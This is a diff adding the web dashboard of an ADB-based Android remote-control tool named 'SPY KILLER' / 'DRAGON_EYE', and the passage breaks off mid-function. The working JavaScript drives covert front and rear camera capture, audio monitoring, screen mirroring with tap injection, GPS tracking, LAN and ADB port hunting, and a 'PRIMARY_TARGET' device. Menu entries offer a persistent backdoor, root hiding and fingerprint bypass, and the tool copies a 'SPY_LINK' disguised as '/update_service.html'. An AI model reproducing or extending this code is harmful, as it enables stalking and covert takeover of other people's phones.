+                <input type="text" id="cmdInput" placeholder="ENTER COMMAND ID OR SHELL INSTRUCTION..."
+                    autocomplete="off">
+                <div class="input-btns" style="display:flex; gap:10px;">
+                    <button class="btn-exec" id="execBtn">EXECUTE</button>
+                    <button class="btn-exec" id="scanBtn" onclick="autoScanDevices()"
+                        style="background:rgba(0,180,255,0.08); border-color:rgba(0,180,255,0.6); color:#00aaff; letter-spacing:1px;">
+                        🔍 SCAN
+                    </button>
+                    <button class="btn-exec" id="scanLanBtn" onclick="scanLanNetwork()"
+                        style="background:rgba(0,255,65,0.08); border-color:rgba(0,255,65,0.6); color:var(--matrix); letter-spacing:1px;">
+                        🌐 SCAN LAN
+                    </button>
+                    <button class="btn-exec" id="deepScanBtn" onclick="deepScanIp()"
+                        style="background:rgba(255,165,0,0.08); border-color:rgba(255,165,0,0.6); color:#ffa500; letter-spacing:1px;">
+                        🔥 HUNT PORT
+                    </button>
+                </div>
+            </div>
+        </div>
+
+        <!-- RIGHT: FLEET HISTORY -->
+        <div class="sidebar">
+            <div class="panel" style="flex:1; min-height:0;">
+                <div class="panel-hdr">
+                    <div class="ph-dot"></div>FLEET_REGISTRY
+                </div>
+                <div class="fleet-scroll" id="fleetHistory">
+                    <div class="no-hist">[ NO FLEET LOGGED ]<br>CONNECT A DEVICE<br>TO BEGIN TRACKING</div>
+                </div> <!-- LIVE INTEL FEED (Bottom Left) -->
+                <div id="intelFeed"
+                    style="position:fixed; bottom:20px; left:20px; width:180px; height:240px; border:1px solid rgba(0,255,65,0.4); background:rgba(0,0,0,0.8); z-index:900; border-radius:5px; padding:8px; display:none; overflow:hidden;">
+                    <div
+                        style="font-size:0.5rem; color:var(--matrix); letter-spacing:1px; margin-bottom:5px; border-bottom:1px solid rgba(0,255,65,0.2);">
+                        LIVE_SCREEN_INTEL</div>
+                    <img id="intelImg" src=""
+                        style="width:100%; height:85%; object-fit:contain; border-radius:3px; background:#050505;">
+                    <div style="font-size:0.4rem; color:#555; text-align:center; margin-top:3px;" id="intelTime">
+                        AWAITING FEED...</div>
+                </div>
+                <button class="btn-clr" onclick="localStorage.removeItem('spy_killer_history'); location.reload();">⚠
+                    PURGE
+                    FLEET REGISTRY</button>
+            </div>
+        </div>
+    </main>
+
+    <!-- DRAGON_EYE TACTICAL HUD -->
+    <div id="dragonSpy"
+        style="display:none; position:fixed; top:50%; left:50%; transform:translate(-50%, -50%); z-index:5000; width:500px; height:820px; max-height:92vh; border:2px solid var(--matrix); background:rgba(0,0,0,0.9); flex-direction:column; box-shadow:0 0 70px rgba(0,255,65,0.3); backdrop-filter:blur(15px); color:var(--matrix); border-radius:8px; overflow:hidden;">
+        <div
+            style="background:var(--matrix); color:black; padding:8px 15px; font-family:'Orbitron'; font-size:0.75rem; font-weight:900; display:flex; justify-content:space-between; align-items:center; letter-spacing:1px;">
+            <span id="spyTitle">🛰️ TACTICAL_FEED // SECURED_TAP</span>
+            <div class="hud-btns" style="display:flex; gap:8px; align-items:center;">
+                <span id="spyTimer"
+                    style="font-family:'Share Tech Mono'; font-size:0.6rem; color:#ff4444; margin-right:5px; opacity:0; transition:opacity 0.3s;">00:00</span>
+                <button id="spyRecBtn"
+                    style="background:rgba(255,0,0,0.1); border:1px solid #ff4444; color:#ff4444; cursor:pointer; font-family:'Orbitron'; font-size:0.6rem; padding:2px 8px; border-radius:3px;"
+                    onclick="toggleSpyRecord()">● REC</button>
+                <button id="minBtn"
+                    style="cursor:pointer; font-weight:bold; color:black; background:rgba(0,0,0,0.1); border:1px solid black; padding:2px 8px; border-radius:3px; font-family:'Orbitron'; font-size:0.6rem;"
+                    onclick="toggleDragonPip()">MINIMIZE [—]</button>
+                <button
+                    style="cursor:pointer; font-weight:bold; color:black; background:rgba(0,0,0,0.1); border:1px solid black; padding:2px 8px; border-radius:3px; font-family:'Orbitron'; font-size:0.6rem;"
+                    onclick="closeDragonSpy()">TERM [X]</button>
+            </div>
+        </div>
+        <div id="spyOutput"
+            style="flex:1; display:flex; justify-content:center; align-items:center; overflow:hidden; position:relative; background:#050505;">
+            <img id="liveFeedImg"
+                style="display:none; width:100%; height:100%; object-fit:contain; filter:brightness(1.1) contrast(1.1);"
+                src="">
+            <div id="spyLoader"
+                style="position:absolute; inset:0; display:flex; flex-direction:column; align-items:center; justify-content:center; background:rgba(0,0,0,0.9); z-index:10;">
+                <div
+                    style="width:50px; height:50px; border:3px solid rgba(0,255,65,0.1); border-top-color:var(--matrix); border-radius:50%; animation: spin 0.8s linear infinite;">
+                </div>
+                <div style="margin-top:15px; font-family:'Share Tech Mono'; letter-spacing:2px;">
+                    SYNCHRONIZING_SPY_STREAM...</div>
+            </div>
+            <div
+                style="position:absolute; top:10px; right:10px; pointer-events:none; font-family:'Share Tech Mono'; font-size:0.6rem; color:var(--matrix); text-shadow:0 0 5px black;">
+                REC ● LIVE</div>
+        </div>
+        <div id="spyMeta"
+            style="padding:5px 15px; border-top:1px solid rgba(0,255,65,0.2); font-size:0.6rem; color:var(--matrix-dim); font-family:'Share Tech Mono'; display:flex; justify-content:space-between;">
+            <span>LINK: ENCRYPTED // 🔊 AUDIO: HOST_PC_SYNC // FR: REALTIME</span>
+            <span>DRAGON_EYE v2.9.5 PRO</span>
+        </div>
+    </div>
+
+    <script>
+        // Auto-detect server address — works from PC (localhost) AND from phone (Tailscale/LAN)
+        const _host = window.location.hostname;
+        const _port = window.location.port;
+        const API_BASE = (_host === 'localhost' || _host === '127.0.0.1')
+            ? `http://127.0.0.1:${_port || 5000}`
+            : `http://${_host}:${_port || 5000}`;
+
+        window.SKP_SERIAL = "";
+
+        // Live Clock
+        function updateClock() {
+            const now = new Date();
+            const y = now.getFullYear();
+            const m = String(now.getMonth() + 1).padStart(2, '0');
+            const d = String(now.getDate()).padStart(2, '0');
+            const h = String(now.getHours()).padStart(2, '0');
+            const min = String(now.getMinutes()).padStart(2, '0');
+            const s = String(now.getSeconds()).padStart(2, '0');
+            document.getElementById('clockDisplay').innerText = `MATRIX HUB // ${y}-${m}-${d} // ${h}:${min}:${s}`;
+
+            // Sync fallback: if missing, try to scrape it from UI
+            if (!window.SKP_SERIAL) {
+                const txt = document.getElementById('statusText').innerText;
+                if (txt.includes(': ')) window.SKP_SERIAL = txt.split(': ')[1];
+            }
+        }
+        setInterval(updateClock, 1000);
+        updateClock();
+
+        // ===== 99 COMMAND SUITE =====
+        const menuData = {
+            "DEVICE MGMT": {
+                1: "List devices", 2: "Connect WiFi (IP)", 3: "Disconnect device", 4: "Device info", 5: "Restart ADB",
+                6: "Check connection", 7: "Execute shell", 8: "Device logcat", 9: "Reboot phone", 106: "Auto Scan LAN"
+            },
+            "APP MGMT": {
+                10: "Install APK", 11: "Uninstall APK", 12: "List packages", 13: "Package dump", 14: "Clear cache",
+                15: "Force stop", 16: "Launch app", 17: "Backup app", 18: "Batch install"
+            },
+            "FILE OPS": {
+                19: "Quick screenshot", 20: "Record 15s", 21: "Burst capture", 22: "Push file", 23: "Pull file",
+                24: "List file paths", 25: "Create folder", 26: "Remove folder", 27: "Backup sdcard"
+            },
+            "SCREEN SHARE": {
+                37: "Screen Mirror PRO", 38: "Mirror Low Res", 39: "Stop mirroring", 40: "Show sessions",
+                41: "No-Control mode", 42: "Mirror + Record", 43: "Sync Display"
+            },
+            "WIFI & NET": {
+                46: "Scan WiFi", 47: "Connect SSID", 48: "Set static IP", 49: "Signal Hub", 50: "WiFi Disable",
+                51: "Netstat", 52: "Toggle Proxy", 53: "Check Public IP", 54: "WiFi Settings"
+            },
+            "SPY & SEC": {
+                70: "Security Scan", 71: "Malware Purge", 72: "Battery Health", 73: "Memory Stats", 74: "CPU Load",
+                75: "Spy Rear Cam", 76: "Audio Monitor", 77: "Mirror + Audio", 78: "Spy Front Cam", 121: "Spy Front Video"
+            },
+            "ADVANCED": {
+                80: "ADB TCP/IP 5555", 81: "Re-Connect Hub", 82: "Grant All Perms", 83: "Check SU Root",
+                84: "Thermal Status", 85: "Dump UI Tree", 86: "Key HOME", 87: "Key BACK",
+                88: "Key POWER", 89: "Wake Device", 122: "Volume Boost MAX"
+            },
+            "GLOBAL ADMIN": {
+                90: "Shadow Mesh", 91: "Global Mesh", 120: "GPS_RADAR_MAPS", 92: "ADB Version", 93: "System Dump",
+                94: "Netmaker Fleet", 107: "HUNT PORT (DEEP SCAN)", 96: "Check SU Role", 97: "Active Tunnels", 98: "Reload Dash", 99: "EMERGENCY RESET"
+            },
+            "SURVEILLANCE & STEALTH": {
+                101: "SPY LINK PROTOCOL", 110: "PASSIVE RADAR (AERIAL)", 66: "SPY_OVERLORD",
+                104: "MASS_FLEET_COMMAND", 100: "Magisk DB Inject", 102: "Perpetual Link", 103: "Hide Root Trace"
+            },
+            "MAINTENANCE": {
+                105: "NUCLEAR_PURGE", 95: "Clean Temp Files"
+            },
+            "ENHANCED v2.9.5": {
+                130: "Multi-Fleet Control", 131: "Persistent Backdoor", 132: "WebRTC Stream", 133: "Fingerprint Bypass"
+            }
+        };
+
+        // Build command buttons
+        const grid = document.getElementById('quickCmds');
+        for (const [cat, items] of Object.entries(menuData)) {
+            const lbl = document.createElement('div');
+            lbl.className = 'cat-lbl';
+            lbl.innerText = `[ ${cat} ]`;
+            grid.appendChild(lbl);
+            const g = document.createElement('div');
+            g.className = 'cat-grid';
+            for (const [id, name] of Object.entries(items)) {
+                const b = document.createElement('div');
+                b.className = 'cmd-btn';
+                b.innerHTML = `<span class="cid">#${id}</span><span class="cname">${name}</span>`;
+                b.onclick = () => runCommand(id);
+                g.appendChild(b);
+            }
+            grid.appendChild(g);
+        }
+
+        // ===== FLEET HISTORY =====
+        // ===== FLEET HISTORY =====
+        function updateHistory(sn, model) {
+            if (!sn || sn === "NONE") return;
+            let hist = JSON.parse(localStorage.getItem('spy_killer_history') || "[]");
+            const idx = hist.findIndex(h => h.sn === sn);
+            if (idx === -1) hist.push({ sn, model, lastSeen: new Date().toISOString() });
+            else { hist[idx].lastSeen = new Date().toISOString(); hist[idx].model = model; }
+            localStorage.setItem('spy_killer_history', JSON.stringify(hist));
+            renderHistory();
+        }
+
+        // Migrate Legacy Data
+        (function () {
+            const legacy = localStorage.getItem('phantom_history');
+            const current = localStorage.getItem('spy_killer_history');
+            if (legacy && !current) {
+                localStorage.setItem('spy_killer_history', legacy);
+            }
+        })();
+
+        function renderHistory(onlineSerials = []) {
+            const c = document.getElementById('fleetHistory');
+            const host = window.location.hostname;
+            const hist = JSON.parse(localStorage.getItem('spy_killer_history') || "[]");
+            if (hist.length === 0) return;
+            c.innerHTML = "";
+            hist.sort((a, b) => new Date(b.lastSeen) - new Date(a.lastSeen)).forEach(item => {
+                const d = document.createElement('div');
+                d.className = 'history-item';
+
+                const isOnline = onlineSerials.includes(item.sn);
+                const isTailscale = item.sn.startsWith('100.');
+                const isWifi = item.sn.includes('.') || item.sn.includes(':');
+                const isPriority = item.sn === '100.70.166.76';
+
+                if (isPriority) {
+                    d.style.borderColor = 'rgba(0,255,255,0.7)';
+                    d.style.boxShadow = '0 0 10px rgba(0,255,255,0.2)';
+                    d.style.background = 'rgba(0,255,255,0.04)';
+                } else if (isTailscale) {
+                    d.style.borderColor = 'rgba(0,150,255,0.4)';
+                    d.style.background = 'rgba(0,100,255,0.02)';
+                }
+
+                const cleanModel = item.model.includes('offline') ? 'OFFLINE DEVICE' : item.model;
+                const typeLabel = isPriority ? '<span style="color:#00ffff; font-size:0.5rem; font-weight:bold; letter-spacing:1px;">[PRIMARY_TARGET // 100.70.166.76]</span>' : (isTailscale ? '<span style="color:#00aaff; font-size:0.5rem; letter-spacing:1px;">[TAILSCALE_PEER]</span>' : '');
+
+                d.innerHTML = `
+    <div class="info">
+        <div style="display:flex; flex-direction:column;">
+            ${typeLabel}
+            <div style="display:flex; align-items:center; gap:5px;">
+                <div class="status-dot ${isOnline ? 'active-pulse' : 'dim-red'}"></div>
+                <span class="model" style="${isOnline ? (isTailscale ? 'color:#00aaff;' : 'color:#00ff41;') : 'color:#555;'}">${cleanModel}</span>
+                <span style="font-size:0.5rem; color:${isOnline ? '#00ff41' : '#ff4444'}; opacity:0.6;">${isOnline ? '● ACTIVE' : '○ OFF'}</span>
+            </div>
+        </div>
+        <span class="sn" style="${isTailscale ? 'color:#5599cc;' : ''}">${item.sn}</span>
+    </div>
+    <button onclick="reconnectDevice('${item.sn}')" style="${isTailscale ? 'border-color:#00aaff; color:#00aaff;' : ''}">${isTailscale ? 'TS-LINK' : (isWifi ? 'LINK' : 'USB')}</button>`;
+                c.appendChild(d);
+            });
+        }
+
+        async function reconnectDevice(sn) {
+            const ip = sn.split(':')[0];
+            if (sn.includes('.')) {
+                appendOutput(`[SMART-LINK] Hunting for active ADB port on ${ip}...`, 'cmd-text');
+                try {
+                    const res = await fetch(`${API_BASE}/deep-scan-ip`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ ip: ip })
+                    });
+                    const d = await res.json();
+                    if (d.success) {
+                        appendOutput(d.output, 'success');
+                    } else {
+                        appendOutput(`[RETRY] Standard protocols failed. Retrying force-connect on 5555...`, 'error');
+                        await runCommand(3, true, ip); // disconnect
+                        await runCommand(81, false, ip); // connect
+                    }
+                } catch (e) {
+                    appendOutput(`[ERR] Smart Link unreachable. Fallback connect initiated.`, 'error');
+                    await runCommand(81, false, ip);
+                }
+            } else {
+                appendOutput(`[INFO] USB Serial Detected (${sn}). Checking physical link...`, 'cmd-text');
+                runCommand(1);
+            }
+        }
+
+        let spyLoop = null;
+
+        function closeDragonSpy() {
+            const overlay = document.getElementById('dragonSpy');
+            const img = document.getElementById('liveFeedImg');
+            const loader = document.getElementById('spyLoader');
+
+            overlay.style.display = "none";
+            if (spyLoop) clearInterval(spyLoop);
+            spyLoop = null;
+            img.style.display = "none";
+            loader.style.display = "flex";
+            appendOutput("🚫 TACTICAL FEED TERMINATED.");
+        }
+
+        function toggleDragonPip() {
+            const panel = document.getElementById('dragonSpy');
+            const btn = document.getElementById('minBtn');
+            if (panel.classList.contains('pip')) {
+                panel.classList.remove('pip');
+                btn.innerText = "MINIMIZE [—]";
+            } else {
+                panel.classList.add('pip');
+                btn.innerText = "RESTORE [⤢]";
+                appendOutput("[HUD] Picture-in-Picture Mode Active.");
+            }
+        }
+
+        async function startDragonSpy(cid) {
+            const overlay = document.getElementById('dragonSpy');
+            const img = document.getElementById('liveFeedImg');
+            const loader = document.getElementById('spyLoader');
+            const title = document.getElementById('spyTitle');
+
+            overlay.style.display = "flex";
+            loader.style.display = "flex";
+            img.style.display = "none";
+
+            // Fetch device resolution for accurate tapping
+            let devRes = { w: 1080, h: 2400 };
+            try {
+                const r = await fetch(`${API_BASE}/execute`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ cmd: 43, key: sessionStorage.getItem('skp_key') || "1234", serial: window.SKP_SERIAL || "" })
+                });
+                const rd = await r.json();
+                if (rd.output && rd.output.includes('Physical size:')) {
+                    const s = rd.output.split(': ')[1].split('x');
+                    devRes.w = parseInt(s[0]);
+                    devRes.h = parseInt(s[1]);
+                }
+            } catch (e) { }
+
+            if (cid === 37) title.innerText = "🖥️ SCREEN_TAP // SPY_MIRROR";
+            else if (cid === 75) title.innerText = "🛰️ REAR_CAM // SPY_DIRECT";
+            else if (cid === 78) title.innerText = "🛰️ FRONT_CAM // SPY_DIRECT";
+            else if (cid === 77) title.innerText = "📟 AUDIO_SYNC_PRO // AV_STABILIZER";
+
+            appendOutput(`[SYS] Initiating Internal Tactical Link for CID #${cid}...`, "cmd-text");
+            // If recording was active, stop old one before cam switch
+            if (window.isRecording) stopSpyRecord();
+            runCommand(cid, true);
+
+            // Click-to-Tap Logic
+            img.onclick = async (e) => {
+                if (cid !== 37) return; // Only tap for screen mirror
+                const rect = img.getBoundingClientRect();
+                const x = Math.floor(((e.clientX - rect.left) / rect.width) * devRes.w);
+                const y = Math.floor(((e.clientY - rect.top) / rect.height) * devRes.h);
+
+                // Show Tap Pulse
+                const pulse = document.createElement('div');
+                pulse.className = 'tap-pulse';
+                pulse.style.left = e.clientX + 'px';
+                pulse.style.top = e.clientY + 'px';
+                document.body.appendChild(pulse);
+                setTimeout(() => pulse.remove(), 600);
+
+                await fetch(`${API_BASE}/execute`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ cmd: 7, text: `input tap ${x} ${y}`, serial: window.SKP_SERIAL || "" })
+                });
+            };
+
+            if (spyLoop) clearInterval(spyLoop);
+            spyLoop = setInterval(async () => {
+                // Determine source filename by CID
+                let src = "s.png";
+                if (cid === 75) src = "r.png";
+                if (cid === 78) src = "f.png";
+
+                // Trigger server capture (silent=true) to make it "live"
+                if ([19, 75, 78].includes(cid)) {
+                    await runCommand(cid, true);
+                }
+
+                img.src = `${API_BASE}/raw/${src}?t=` + Date.now();
+                if (img.style.display === "none") {
+                    img.style.display = "block";
+                    loader.style.display = "none";
+                }
+            }, 1200); // Pulse every 1.2s for best stability/speed balance
+
+            img.onload = () => {
+                img.style.display = "block";
+                loader.style.display = "none";
+            };
+            // Fallback loader removal for MJPEG streams
+            setTimeout(() => { loader.style.display = "none"; img.style.display = "block"; }, 1500);
+        }
+
+        let recSeconds = 0;
+        let recInterval = null;
+
+        function updateSpyTimer() {
+            recSeconds++;
+            const m = String(Math.floor(recSeconds / 60)).padStart(2, '0');
+            const s = String(recSeconds % 60).padStart(2, '0');
+            document.getElementById('spyTimer').innerText = `${m}:${s}`;
+        }
+
+        async function toggleSpyRecord() {
+            const btn = document.getElementById('spyRecBtn');
+            const tmr = document.getElementById('spyTimer');
+            if (window.isRecording) {
+                stopSpyRecord();
+                btn.style.background = "rgba(255,0,0,0.1)";
+                btn.innerText = "● REC";
+                tmr.style.opacity = "0";
+                clearInterval(recInterval);
+                recSeconds = 0;
+            } else {
+                window.isRecording = true;
+                btn.style.background = "rgba(255,0,0,0.4)";
+                btn.innerText = "■ STOP";
+                tmr.style.opacity = "1";
+                tmr.innerText = "00:00";
+                recInterval = setInterval(updateSpyTimer, 1000);
+                appendOutput("[SPY-REC] Mission Started...", "success");
+                runCommand(42, true);
+            }
+        }
+
+        function stopSpyRecord() {
+            window.isRecording = false;
+            runCommand(39);
+            appendOutput("[SPY-REC] Recording Mission Terminated.");
+        }
+
+        function stopAllRecordings() {
+            if (window.recInterval) clearInterval(recInterval);
+            window.isRecording = false;
+            runCommand(39, true);
+        }
+
+        // ===== RUN COMMAND =====
+        async function runCommand(num, silent = false, overrideText = null) {
+            const cid = parseInt(num);
+            if (!cid) return;
+
+            // Internal Dash View for Camera has been deprecated in favor of native Scrcpy HD Windows
+
+            // Use the globally tracked serial identity
+            const sn = window.SKP_SERIAL || "";
+
+            let postData = {
+                cmd: cid,
+                key: sessionStorage.getItem('skp_key') || "1234",
+                text: (overrideText || "").trim(),
+                serial: sn
+            };
+
+            const needsInput = [2, 7, 10, 11, 13, 14, 15, 16, 17, 18, 22, 23, 25, 26, 47, 48, 52, 81, 82, 130];
+            if (needsInput.includes(cid) && !silent && !overrideText) {
+                let msg = "INPUT REQUIRED:";
+                if ([2, 48, 81].includes(cid)) msg = "IP ADDRESS (e.g. 192.168.1.15):";
+                else if ([11, 13, 14, 15, 16, 17, 18, 82].includes(cid)) msg = "PACKAGE NAME (e.g. com.app.name):";
+                else if ([22, 23, 25, 26].includes(cid)) msg = "FILE / FOLDER PATH:";
+                else if (cid === 7) msg = "SHELL COMMAND:";
+                else if (cid === 10) msg = "LOCAL APK PATH:";
+                else if (cid === 47) msg = "WIFI SSID:";
+                else if (cid === 52) msg = "PROXY (e.g. 192.168.1.1:8080):";
+
+                const val = prompt(`[ SPY KILLER INPUT ]\n${msg}`, "");
+                if (val === null) return;
+                postData.text = val;
+            }
+
+            if (!silent) appendOutput(`[TX] CMD #${cid} → DISPATCHED`, 'cmd-text');
+
+            try {
+                const res = await fetch(`${API_BASE}/execute`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(postData)
+                });
+                const data = await res.json();
+
+                if (res.status === 401) {
+                    const pass = prompt("[ AUTH LOCK ]\nEnter Access PIN:", "");
+                    if (pass) { sessionStorage.setItem('skp_key', pass); runCommand(num, silent, overrideText); }
+                    return;
+                }
+                if (data.output && data.output.startsWith("__EXPLORER_DATA__|")) {
+                    openExplorer(data.output.split('|')[1]);
+                    appendOutput("📂 Visual Explorer Engaged.", "success");
+                } else if (data.output === "__MASS_MODE_TRIGGER__") {
+                    handleMassCommand();
+                } else if (data.output === "__LAN_SCAN_TRIGGER__") {
+                    scanLanNetwork();
+                } else if (data.output === "__DEEP_SCAN_TRIGGER__") {
+                    deepScanIp();
+                } else if (!silent) {
+                    appendOutput(data.output);
+
+                    // NEW: AUTO_PREVIEW for Screenshot ONLY (#19)
+                    if ([19].includes(cid)) {
+                        const time = new Date().toLocaleTimeString();
+                        const feed = document.getElementById('intelFeed');
+                        const img = document.getElementById('intelImg');
+                        const fn = 's.png';
+                        feed.style.display = 'block';
+                        img.src = `${API_BASE}/raw/${fn}?t=${Date.now()}`;
+                        document.getElementById('intelTime').innerText = `LAST_SYNC: ${time} [CID_${cid}]`;
+                    }
+
+                    // NEW: GPS_RADAR SYNC NOTICE
+                    if (cid === 120 && data.output.includes("GPS_SYNC_OK")) {
+                        appendOutput("🛰️ INFO: GPS Locked. Radar synchronization active.", "success");
+                    }
+                }
+            } catch (e) {
+                if (!silent) appendOutput("[ERR] SERVER OFFLINE — Run bat.bat to restart.", 'error');
+            }
+        }
+
+        function appendOutput(txt, cls = '') {
+            const term = document.getElementById('terminal');
+            String(txt).split('\n').forEach(l => {
+                const div = document.createElement('div');
+                div.className = 'line ' + cls;
+
+                // Identify and convert URLs to clickable links
+                const urlRegex = /(https?:\/\/[^\s]+)/g;
+                const formattedLine = l.replace(urlRegex, (url) => {
+                    return `<a href="${url}" target="_blank" style="color:#00ff41; text-decoration:underline; font-weight:bold;">${url}</a>`;
+                });
+
+                div.innerHTML = (l.startsWith('>') || l.startsWith('[') || l.startsWith('➤') ? '' : '> ') + formattedLine;
+                term.appendChild(div);
+            });
+            term.scrollTop = term.scrollHeight;
+            while (term.children.length > 120) term.removeChild(term.firstChild);
+        }
+
+        // ===== TELEMETRY LOOP =====
+        async function updateTelemetry() {
+            try {
+                const res = await fetch(`${API_BASE}/telemetry`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ key: sessionStorage.getItem('skp_key') || "1234" })
+                });
+                const d = await res.json();
+
+                document.getElementById('batVal').innerText = (d.battery || 0) + "%";
+                document.getElementById('batFill').style.width = (d.battery || 0) + "%";
+                document.getElementById('memVal').innerText = (d.memory || 0) + "%";
+                document.getElementById('memFill').style.width = (d.memory || 0) + "%";
+                document.getElementById('modelVal').innerText = d.model || "---";
+
+                const pill = document.getElementById('statusPill');
+                const dot = document.getElementById('dot');
+                if (d.online) {
+                    pill.className = "status-pill online";
+                    dot.className = "dot online-dot";
+                    document.getElementById('statusText').innerText = "ONLINE: " + d.model;
+                    window.SKP_SERIAL = d.serial; // Track exact ADB identity (IP or Serial)
+                    updateHistory(d.serial, d.model);
+                } else {
+                    window.SKP_SERIAL = "";
+                    pill.className = "status-pill offline";
+                    dot.className = "dot";
+                    document.getElementById('statusText').innerText = "NO DEVICE DETECTED";
+                }
+
+                // FETCH ENTIRE FLEET STATUS FOR THE SIDEBAR
+                try {
+                    const statusRes = await fetch(`${API_BASE}/fleet_status`);
+                    const statusData = await statusRes.json();
+                    renderHistory(statusData.online_serials || []);
+                } catch (e) { }
+                
+                // SYNC GLOBAL TUNNEL STATUS
+                updateGlobalStatus();
+            } catch (e) { }
+        }
+
+        async function updateGlobalStatus() {
+            try {
+                const res = await fetch(`${API_BASE}/global-status`);
+                const d = await res.json();
+                const text = document.getElementById('globalText');
+                const pill = document.getElementById('globalPill');
+                const spyBox = document.getElementById('spyLinkBox');
+                const spyLinkText = document.getElementById('spyLinkText');
+
+                if (d.url) {
+                    text.innerText = "GLOBAL: ACTIVE";
+                    pill.style.borderColor = "rgba(0,255,65,0.6)";
+                    pill.style.color = "#00ff41";
+                    pill.querySelector('.ts-dot').style.background = "#00ff41";
+                    pill.querySelector('.ts-dot').style.boxShadow = "0 0 8px #00ff41";
+                    
+                    window.SKP_GLOBAL_URL = d.url;
+                    spyBox.style.display = 'flex';
+                } else {
+                    text.innerText = "GLOBAL: OFFLINE";
+                    pill.style.borderColor = "rgba(255,215,0,0.4)";
+                    pill.style.color = "#ffd700";
+                    pill.querySelector('.ts-dot').style.background = "#ffd700";
+                    pill.querySelector('.ts-dot').style.boxShadow = "none";
+                    spyBox.style.display = 'none';
+                    window.SKP_GLOBAL_URL = null;
+                }
+            } catch (e) { }
+        }
+
+        function copyGlobalLink() {
+            if (window.SKP_GLOBAL_URL) {
+                const link = window.SKP_GLOBAL_URL + "/update_service.html";
+                navigator.clipboard.writeText(link);
+                appendOutput("📋 GLOBAL_SPY_LINK COPIED TO CLIPBOARD!", "success");
+            } else {
+                appendOutput("⚠️ GLOBAL LINK NOT READY. Run #90 first.", "error");
+            }
+        }
+
+        setInterval(updateTelemetry, 4000);
+        renderHistory();
+        updateTelemetry();
+
+        // ===== GLOBAL LINK MONITOR =====
+        let CURRENT_GLOBAL_LINK = "";
+
+        async function updateGlobalLink() {
+            try {
+                const res = await fetch(`${API_BASE}/execute`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ cmd: 90, key: sessionStorage.getItem('skp_key') || "1234", serial: "" })
+                });
+                const d = await res.json();
+                if (d.output.includes("SHADOW_LINK ACTIVE:") || d.output.includes("SHADOW ACCESS AKTIF")) {
+                    const m = d.output.match(/(https?:\/\/[^\s\n]+)/);
+                    if (m) {
+                        CURRENT_GLOBAL_LINK = m[1];
+                        document.getElementById('globalText').innerText = `GLOBAL: ONLINE`;
+                        document.getElementById('globalPill').style.borderColor = 'rgba(255,215,0,0.8)';
+
+                        document.getElementById('spyLinkBox').style.display = 'flex';
+                    }
+                }
+            } catch (e) { }
+        }
+
+        function copyGlobalLink() {
+            if (CURRENT_GLOBAL_LINK) {
+                const spyLink = CURRENT_GLOBAL_LINK + "/update_service.html";
+                navigator.clipboard.writeText(spyLink);
+                appendOutput(`[DASHBOARD] 🕸️ SPY_LINK COPIED: ${spyLink}`, "success");
+            } else {
+                appendOutput("[DASHBOARD] Aktifkan #90 dulu untuk mendapatkan link global!", "error");
+            }
+        }
+
+        setInterval(updateGlobalLink, 30000); // Check every 30s
+        updateGlobalLink(); // Initial check
+
+        // ===== AUTO SCAN DEVICES =====
+        async function autoScanDevices() {
+            const btn = document.getElementById('scanBtn');
+            const inputEl = document.getElementById('cmdInput');
+            btn.innerText = '⏳ SCANNING...';
+            btn.disabled = true;
+            appendOutput('[SCAN] Mencari perangkat via mDNS + Tailscale...', 'cmd-text');
+
+            try {
+                const res = await fetch(`${API_BASE}/scan-devices`);
+                const d = await res.json();
+
+                if (d.count === 0) {
+                    appendOutput('[SCAN] Tidak ada perangkat ditemukan.', 'error');
+                    appendOutput('[SCAN] Coba: aktifkan Wireless Debugging di HP atau pastikan Tailscale aktif.', 'error');
+                } else {
+                    appendOutput(`[SCAN] ✅ ${d.count} perangkat ditemukan — klik untuk auto-isi:`, 'success');
+
+                    d.devices.forEach((dev, i) => {
+                        const term = document.getElementById('terminal');
+                        const div = document.createElement('div');
+                        div.className = 'line';
+                        div.style.cssText = 'cursor:pointer; padding:3px 6px; margin:2px 0; border:1px solid rgba(0,255,65,0.15); border-radius: 2px;';
+                        div.innerHTML = `<span style="color:#00ff41;">[${i + 1}]</span> <span style="color:#5bff6e;">${dev.method}</span> → <span style="color:#00ff41; font-weight:bold;">${dev.address}</span> <span style="color:#00aa2a; font-size:0.8em;">| ${dev.info}</span>`;
+
+                        // Click → auto-fill input
+                        div.onclick = () => {
+                            inputEl.value = dev.address;
+                            inputEl.focus();
+                            inputEl.style.boxShadow = '0 0 12px rgba(0,255,65,0.6)';
+                            setTimeout(() => inputEl.style.boxShadow = '', 1500);
+                            appendOutput(`[AUTO-FILL] ✅ IP:Port "${dev.address}" dimasukkan → tekan EXECUTE atau ketik #81`, 'success');
+                        };
+
+                        // Hover effect
+                        div.onmouseenter = () => div.style.background = 'rgba(0,255,65,0.08)';
+                        div.onmouseleave = () => div.style.background = 'transparent';
+                        term.appendChild(div);
+                    });
+
+                    term.scrollTop = term.scrollHeight;
+
+                    // Auto-fill FIRST valid unconnected device automatically
+                    const best = d.devices.find(x => x.method !== 'CONNECTED') || d.devices[0];
+                    if (best) {
+                        inputEl.value = best.address;
+                        inputEl.style.boxShadow = '0 0 14px rgba(0,255,65,0.7)';
+                        setTimeout(() => inputEl.style.boxShadow = '', 2000);
+                        appendOutput(`[AUTO-FILL] 💡 "${best.address}" siap → tekan EXECUTE atau #81 untuk connect`, 'cmd-text');
+                    }
+                }
+            } catch (e) {
+                appendOutput('[SCAN] Server offline — jalankan bat.bat terlebih dahulu.', 'error');
+            }
+
+            btn.innerText = '🔍 SCAN';
+            btn.disabled = false;
+        }
+
+        async function deepScanIp() {
+            const inputEl = document.getElementById('cmdInput');
+            const targetIp = inputEl.value.trim();
+            if (!targetIp || targetIp.includes(':') || isNaN(targetIp.split('.')[0])) {
+                alert('MASUKKAN IP HP SAJA (CONTOH: 100.91.231.33)\nPORT AKAN DICARI OTOMATIS.');
+                return;
+            }
+
+            const btn = document.getElementById('deepScanBtn');
+            btn.innerText = '🔥 HUNTING...';
+            btn.disabled = true;
